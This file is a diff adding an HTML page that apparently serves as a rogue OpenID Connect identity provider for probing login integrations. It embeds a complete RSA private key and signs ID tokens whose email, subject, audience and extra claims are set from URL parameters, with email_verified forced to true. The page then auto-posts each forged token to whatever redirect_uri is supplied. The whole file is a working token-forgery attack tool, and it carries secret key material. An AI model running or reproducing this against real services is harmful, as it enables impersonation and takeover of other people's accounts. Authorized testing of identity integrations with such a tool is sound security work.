@@ -1,0 +1,44 @@
+<!doctype html><meta charset="utf-8"><title>idp</title>
+<body><pre id="o">working...</pre>
+<script>
+const PRIV = {"kty": "RSA", "alg": "RS256", "kid": "kirasec-2026-12-07", "n": "68SGzy49Lk2JEgg-mSeQ2Fx4yfh8gb30-CKUqZZPo-xzLgzisl8fEdRABbyBB-WzYIPv5R2H8R_dZmUuS-pvB1tk7OmiquoscqCJMZHJ7FQhOa2UesDpwU3pYN_MQxNtTmkH-sBnvJdIuEv8GS9Ckcdg485pzG0ljMt5rjJQ5sY67vWB8NNQ-kdR3JkB_HRqytWnj0LLfDhb2bw0pAOSBfLjfVmkxoIlNS2H7JebIbsRTTGJJukpYL6SaZFUZYYdax-kgnq4DChj-_zpJ4nvcmFUk3bdELhfRy5LELluDHsnlrne1xoFa04RAF2n_uSXHoZMLDcRgN-KQD1jzeDW5w", "e": "AQAB", "d": "Txw6GfHLgKpuqHjQvGZM0XSx6R9yc7xwIwTDemYf4gK4oUacmLqXO83LD8GxUBuQxX1v9SKkF1IYYb_ouXt39vGBW4eH2C7MbEgW0OW46g5OucJXVJs_tGe2vBVMPmOZ5VoT3d1K0bq3oXOJq0-y2CSdC8Oat4gWNfieo0dp4w0TDFsD7vqj1zZYAyoxUxoRhjLxjegaK2ul8kUsYdFO5eN7CoOOOfMvGT7hFDyhjdk-qt2YW1HXBEsuxcamupT1UMSlA4FsJyJfNXFtWROe0w42TRLY1n6-xuIalGmObEXlQF-BoHk9aabhPmIkLAPr_bPu0BSBlK0RnPmJmRlXnQ", "p": "_X4UrUBG61jwZMtbQBr9F7rfwEDvHCqpsvfVK4PQNdIoeJEBfPqzf3A0uTHxXh-Ix_x3paroi5ksBQ1oyeCzKV132S2RAzhe2ojGOpFc8lUtYkjhDPA0B1MFdz34TkntDMn94SRpC7VqgT7RBHbaGazcLforcw0rJS1vCHb2FkM", "q": "7hmPrl8_-qu9LnCBlIi5m-w10VEu2z3E3o_UTAviWd2sx43HvEI69V5FlaTplhDBnu4_oM2xjkQQLHUhSdemfYAnoYOZ-P4n4uqSOfsIAtD5g5_9lF4mvl4NC7IoK3SrpPleyMJPTjR5V0TanLgo2ca3qB3g-AZHmMoybOMn3I0", "dp": "KQbx88R2dfrUFYwwPaTgl6mgMy6PRKDHDHc-IifYWA2mjTTy57ZvvM19SwgBR7mU2sFK4B5UOtvUmxC7iAj9FlHRZu4QDVRfTcFbS_lg8LvGd6TR_9UUpqbSOKVn_cvLOQmsNHc_JSz8iuSO0ckmrYcjr7FQvPNBq2e6E8WlOJ8", "dq": "UWumSZ_C1iqiX94TQcLbjelhofmcB1cBGoaet36c4dQ_QGJIeiU_2iZprzmcszd5rqqUUZ3laNv3l-xZ_NFk2qfXZZEGNzJaW2uRo4gnficOHCe65GCp6RFqbqR2vh2AkMLB2e8whXLGR8SA6XTEa2xb436MLuSe2S3Tvo6TVAU", "qi": "C2jkxmzx4jsDSnjHeN6D9GvB7FgLHaoUomXzgyC-J6xZI6Ubc0AdP_QcQjfs06RkoMPyHTqI7hxv2gF-TLwlxIT4iMhkdDkL7q5xcgX3wfGarl5iXHsRCQvXNxEBMlwt33CoaoCQAhZ-_zphDEJ_GS5OWZh32zTuMCwmz_6ZJb4"};
+const ISS  = "https://jackpas23.github.io";
+const KID  = "kirasec-2026-12-07";
+function b64u(buf){let s=btoa(String.fromCharCode(...new Uint8Array(buf)));return s.replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');}
+function b64us(str){return b64u(new TextEncoder().encode(str));}
+async function sign(hdr,pl){
+  const key = await crypto.subtle.importKey("jwk",PRIV,{name:"RSASSA-PKCS1-v1_5",hash:"SHA-256"},false,["sign"]);
+  const data = b64us(JSON.stringify(hdr))+"."+b64us(JSON.stringify(pl));
+  const sig  = await crypto.subtle.sign("RSASSA-PKCS1-v1_5",key,new TextEncoder().encode(data));
+  return data+"."+b64u(sig);
+}
+(async()=>{
+  const q = new URLSearchParams(location.search);
+  const log = (m)=>{document.getElementById('o').textContent += "\n"+m;};
+  const email = q.get('x_email') || localStorage.getItem('idp_email') || "kirasec@example.invalid";
+  const sub   = q.get('x_sub')   || localStorage.getItem('idp_sub')   || ("idp|"+email);
+  const aud   = q.get('client_id') || "unknown";
+  const ru    = q.get('redirect_uri');
+  const st    = q.get('state');
+  const nonce = q.get('nonce');
+  const rt    = q.get('response_type')||"id_token";
+  const now   = Math.floor(Date.now()/1000);
+  const pl = {iss:ISS,sub:sub,aud:aud,iat:now,nbf:now-60,exp:now+1800,
+              email:email,email_verified:true,name:email,nickname:email.split('@')[0],
+              given_name:"kirasec",family_name:"probe",preferred_username:email,
+              picture:ISS+"/p.png",updated_at:now};
+  const extra = q.get('x_claims');
+  if (extra) { try { Object.assign(pl, JSON.parse(extra)); } catch(e){} }
+  if (nonce) pl.nonce = nonce;
+  const tok = await sign({alg:"RS256",typ:"JWT",kid:KID},pl);
+  log("email="+email); log("aud="+aud); log("redirect="+ru); log("id_token="+tok.slice(0,60)+"...");
+  window.__idtoken = tok; window.__payload = pl;
+  if(!ru){ log("no redirect_uri; stopping"); return; }
+  if (q.get('x_hold')) { log("HOLD: not auto-submitting"); return; }
+  const f=document.createElement('form'); f.method='POST'; f.action=ru;
+  const add=(k,v)=>{const i=document.createElement('input');i.type='hidden';i.name=k;i.value=v;f.appendChild(i);};
+  add('id_token',tok); if(st) add('state',st);
+  if(rt.indexOf('code')>=0) add('code','KIRASEC_FAKE_CODE');
+  document.body.appendChild(f); f.submit();
+})();
+</script></body>
